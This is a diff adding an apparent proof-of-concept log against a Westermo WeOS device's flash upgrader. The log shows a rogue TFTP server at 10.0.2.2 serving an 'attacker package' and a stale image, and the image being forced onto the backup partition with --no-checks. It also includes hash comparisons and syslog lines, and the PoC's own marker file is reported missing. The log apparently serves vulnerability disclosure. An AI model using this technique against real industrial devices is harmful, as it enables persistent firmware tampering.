@@ -1,0 +1,248 @@
+Please press Enter to activate this console.=== B10-10 PoC [0] environment ===
+Tue Dec 29 03:15:56 UTC 2026
+4.19.58-582
+dev:    size   erasesize  name
+mtd0: 000c0000 00040000 "Barebox"
+mtd1: 00040000 00040000 "BareboxEnv"
+mtd2: 03800000 00040000 "Linux_main"
+mtd3: 03800000 00040000 "Linux_backup"
+mtd4: 00f00000 00040000 "Config"
+active root: /dev/mtdblock2 / squashfs ro,relatime 0 0
+platform: family=Dagger product=Standard
+upgrade server: 10.0.2.2 (attacker, TFTP); client address:     inet 10.0.2.15/24 scope global netd:dhcpvlan1
+Linux_backup sha256 BEFORE: 34f50c32c7405973d4de7d9261b82a6381c4e4ad9028c7059d085a1900878767   vendor image: 34f50c32c7405973d4de7d9261b82a6381c4e4ad9028c7059d085a1900878767
+=== B10-10 PoC [1] negative control: tampered image with stale SHA-1 postfix, normal checks ===
+--- upgrade -b -R Linux_backup 10.0.2.2 stale.bin
+Disabling auxiliary services.
+Available RAM: 477 MB
+Connecting to 10.0.2.2:21 (10.0.2.2:21)
+wget: can't connect to remote host (10.0.2.2): Connection refused
+Failed FTP download, trying TFTP ...
+Connecting to 10.0.2.2 (10.0.2.2:69)
+stale.bin              2% |                                |  390k  0:00:47 ETA
+stale.bin              7% |**                              | 1520k  0:00:23 ETA
+stale.bin             13% |****                            | 2552k  0:00:19 ETA
+stale.bin             19% |******                          | 3643k  0:00:16 ETA
+stale.bin             25% |********                        | 4812k  0:00:14 ETA
+stale.bin             30% |*********                       | 5842k  0:00:13 ETA
+stale.bin             36% |***********                     | 6976k  0:00:12 ETA
+stale.bin             41% |*************                   | 8010k  0:00:11 ETA
+stale.bin             47% |***************                 | 9026k  0:00:10 ETA
+stale.bin             53% |*****************               |  9.9M  0:00:08 ETA
+stale.bin             57% |******************              | 10.8M  0:00:07 ETA
+stale.bin             63% |********************            | 11.9M  0:00:06 ETA
+stale.bin             68% |*********************           | 12.8M  0:00:05 ETA
+stale.bin             73% |***********************         | 13.7M  0:00:04 ETA
+stale.bin             80% |*************************       | 14.9M  0:00:03 ETA
+stale.bin             86% |***************************     | 16.0M  0:00:02 ETA
+stale.bin             91% |*****************************   | 17.0M  0:00:01 ETA
+stale.bin             97% |******************************* | 18.1M  0:00:00 ETA
+stale.bin            100% |********************************| 18.6M  0:00:00 ETA
+stale.bin            100% |********************************| 18.6M  0:00:00 ETA
+stale.bin            100% |********************************| 18.6M  0:00:00 ETA
+   Type: SquashFS
+     ID: OK (Dagger/Standard)
+   Size: OK
+    CRC: Failed, expected 0x0000000 got 0xE9DA96A34229F5!
+Failed verifying file CRC!
+Re-enabling auxiliary services.
+rc=45
+Linux_backup sha256 AFTER control: 34f50c32c7405973d4de7d9261b82a6381c4e4ad9028c7059d085a1900878767
+=== B10-10 PoC [2] attacker package from the (fake) upgrade server ===
+--- upgrade -b -R Linux_backup 10.0.2.2 B10-10.pkg
+Disabling auxiliary services.
+Available RAM: 478 MB
+Connecting to 10.0.2.2:21 (10.0.2.2:21)
+wget: can't connect to remote host (10.0.2.2): Connection refused
+Failed FTP download, trying TFTP ...
+Connecting to 10.0.2.2 (10.0.2.2:69)
+B10-10.pkg             1% |                                |  249k  0:01:16 ETA
+B10-10.pkg             7% |**                              | 1367k  0:00:26 ETA
+B10-10.pkg            12% |***                             | 2352k  0:00:21 ETA
+B10-10.pkg            17% |*****                           | 3328k  0:00:19 ETA
+B10-10.pkg            22% |*******                         | 4344k  0:00:17 ETA
+B10-10.pkg            27% |********                        | 5222k  0:00:16 ETA
+B10-10.pkg            32% |**********                      | 6285k  0:00:14 ETA
+B10-10.pkg            37% |***********                     | 7208k  0:00:13 ETA
+B10-10.pkg            42% |*************                   | 8185k  0:00:12 ETA
+B10-10.pkg            47% |***************                 | 9175k  0:00:11 ETA
+B10-10.pkg            53% |*****************               | 10.0M  0:00:09 ETA
+B10-10.pkg            58% |******************              | 11.0M  0:00:08 ETA
+B10-10.pkg            63% |********************            | 12.0M  0:00:07 ETA
+B10-10.pkg            68% |*********************           | 12.9M  0:00:06 ETA
+B10-10.pkg            73% |***********************         | 13.8M  0:00:05 ETA
+B10-10.pkg            79% |*************************       | 14.9M  0:00:04 ETA
+B10-10.pkg            84% |***************************     | 15.9M  0:00:03 ETA
+B10-10.pkg            89% |****************************    | 16.8M  0:00:02 ETA
+B10-10.pkg            94% |******************************  | 17.8M  0:00:01 ETA
+B10-10.pkg           100% |********************************| 18.8M  0:00:00 ETA
+B10-10.pkg           100% |********************************| 18.8M  0:00:00 ETA
+find: /upgrade/Dagger/Standard/WeOS-*.bin: No such file or directory
+WeOS Flash Upgrade Tool
+--------------------------------------------------------------------------------
+Usage: upgrade [-bfkluns] [-r mtd-device] [-R mtd-label] [server] <image>
+ -f, --filtered                File has been filtered (HTTP upload)
+                               Silently ignored if no server is given
+ -n, --no-checks               Disable image validation, CRC calculation etc.
+ -r, --mtd-device </dev/mtdN>  MTD device node to flash
+ -R, --mtd-label  <Label>      MTD Label to flash, see /proc/mtd for list
+ -D, --debug                   Enable debug mode, for developers only
+ -q, --quiet                   Disable non-parse:able output, like progress bars
+ -P, --postinst                Enable postinst mode
+ -L, --logfile FILE            Redirect stdout + stderr output to FILE
+ [server]                      Optional server address, for netflash compat.
+ <image>                       Image file name, or URL to flash
+--------------------------------------------------------------------------------
+The following options are accepted and ignored for netflash compatibility:
+ -b, --no-reboot               Do not reboot
+ -k, -K, --no-kill             Do not kill processes
+ -l, -u, --lock, --unlock      Lock/Unlock flash
+ -s, --stop-at-end             Stop flash/erase at end
+ -X arg                        Bootloader check
+ -O arg                        Device tree check
+ -S arg                        Flash ID check
+--------------------------------------------------------------------------------
+Copyright (C) 2013-2018  Westermo Teleindustri AB
+Unpacking WeOS (from /upgrade/download)...
+Setting up WeOS (5.8.2-1)...
+dpkg: postinst failed, exit code 32512
+Re-enabling auxiliary services.
+rc=0
+Linux_backup sha256 AFTER attacker package: fa938af05ce383e6e76c78edb8f9586dc3fa42a3caa79acfd4ba0f7765b4f68c   forged.bin: dd949dbf09a91fef463906ac540690ac3c571ce08e401217695823e1df267a98
+mount /dev/mtdblock3 rc=0 ; content of the flashed Linux_backup image:
+cat: can't open '/mnt/poc/boot/POC-B10-10.txt': No such file or directory
+family=Dagger product=Standard
+flashed /bin/upgrade is byte-identical to the vendor's
+=== B10-10 PoC [3] CLI 'force' switch (-n/--no-checks): same stale image, now accepted ===
+--- upgrade -n -b -R Linux_backup 10.0.2.2 stale.bin
+Disabling auxiliary services.
+Available RAM: 478 MB
+Connecting to 10.0.2.2:21 (10.0.2.2:21)
+wget: can't connect to remote host (10.0.2.2): Connection refused
+Failed FTP download, trying TFTP ...
+Connecting to 10.0.2.2 (10.0.2.2:69)
+stale.bin              2% |                                |  431k  0:00:43 ETA
+stale.bin              8% |**                              | 1532k  0:00:22 ETA
+stale.bin             13% |****                            | 2570k  0:00:19 ETA
+stale.bin             19% |******                          | 3712k  0:00:16 ETA
+stale.bin             24% |*******                         | 4720k  0:00:15 ETA
+stale.bin             30% |*********                       | 5783k  0:00:13 ETA
+stale.bin             36% |***********                     | 6947k  0:00:12 ETA
+stale.bin             42% |*************                   | 8061k  0:00:10 ETA
+stale.bin             47% |***************                 | 9149k  0:00:09 ETA
+stale.bin             53% |*****************               |  9.9M  0:00:08 ETA
+stale.bin             59% |*******************             | 11.0M  0:00:07 ETA
+stale.bin             65% |********************            | 12.1M  0:00:06 ETA
+stale.bin             70% |**********************          | 13.2M  0:00:05 ETA
+stale.bin             76% |************************        | 14.2M  0:00:04 ETA
+stale.bin             82% |**************************      | 15.3M  0:00:03 ETA
+stale.bin             88% |****************************    | 16.4M  0:00:02 ETA
+stale.bin             93% |******************************  | 17.4M  0:00:01 ETA
+stale.bin            100% |********************************| 18.6M  0:00:00 ETA
+stale.bin            100% |********************************| 18.6M  0:00:00 ETA
+stale.bin            100% |********************************| 18.6M  0:00:00 ETA
+   Type: SquashFS
+   Size: OK
+    CRC: Failed, expected 0x0000000 got 0xE9DA96A34229F5!
+User requested --no-checks, will ignore error checks.
+ERROR: Failed querying device-tree:boot_partition
+Flashing /dev/mtd3 ...
+0%
+1%
+2%
+4%
+5%
+6%
+8%
+9%
+10%
+12%
+13%
+14%
+16%
+17%
+18%
+20%
+21%
+22%
+24%
+25%
+26%
+28%
+29%
+30%
+32%
+33%
+34%
+36%
+37%
+38%
+40%
+41%
+42%
+44%
+45%
+46%
+48%
+49%
+50%
+52%
+53%
+54%
+56%
+57%
+58%
+60%
+61%
+62%
+64%
+65%
+66%
+68%
+69%
+70%
+72%
+73%
+74%
+76%
+77%
+78%
+80%
+81%
+82%
+84%
+85%
+86%
+88%
+89%
+90%
+92%
+93%
+94%
+96%
+97%
+98%
+100%
+Done.
+Re-enabling auxiliary services.
+rc=0
+Linux_backup sha256 AFTER --no-checks: 65dae24b68e4f14cf88032a7ae54f146d61255d86267f8b89245201428e78618   stale.bin: 65dae24b68e4f14cf88032a7ae54f146d61255d86267f8b89245201428e78618
+=== B10-10 PoC [4] syslog lines emitted by the vendor upgrader ===
+Dec 29 03:16:00 envoy-12-34-50 upgrade[1280]: Available RAM: 477 MB
+Dec 29 03:16:00 envoy-12-34-50 upgrade[1280]: Failed FTP download, trying TFTP ...
+Dec 29 03:16:18 envoy-12-34-50 upgrade[1280]:    Type: SquashFS
+Dec 29 03:16:18 envoy-12-34-50 upgrade[1280]:      ID: OK (Dagger/Standard)
+Dec 29 03:16:18 envoy-12-34-50 upgrade[1280]:    Size: OK
+Dec 29 03:16:18 envoy-12-34-50 upgrade[1280]:     CRC: Failed, expected 0x0000000 got 0xE9DA96A34229F5!
+Dec 29 03:16:24 envoy-12-34-50 upgrade[1323]: Available RAM: 478 MB
+Dec 29 03:16:24 envoy-12-34-50 upgrade[1323]: Failed FTP download, trying TFTP ...
+Dec 29 03:16:49 envoy-12-34-50 upgrade[1389]: Available RAM: 478 MB
+Dec 29 03:16:49 envoy-12-34-50 upgrade[1389]: Failed FTP download, trying TFTP ...
+Dec 29 03:17:07 envoy-12-34-50 upgrade[1389]:    Type: SquashFS
+Dec 29 03:17:07 envoy-12-34-50 upgrade[1389]:    Size: OK
+Dec 29 03:17:07 envoy-12-34-50 upgrade[1389]:     CRC: Failed, expected 0x0000000 got 0xE9DA96A34229F5!
+Dec 29 03:17:07 envoy-12-34-50 upgrade[1389]: User requested --no-checks, will ignore error checks.
+Dec 29 03:17:07 envoy-12-34-50 upgrade[1389]: ERROR: Failed querying device-tree:boot_partition
+Dec 29 03:17:07 envoy-12-34-50 upgrade[1389]:  Flashing /dev/mtd3 ... 
+Dec 29 03:17:09 envoy-12-34-50 upgrade[1389]:  Done.
+=== B10-10 POC DONE ===
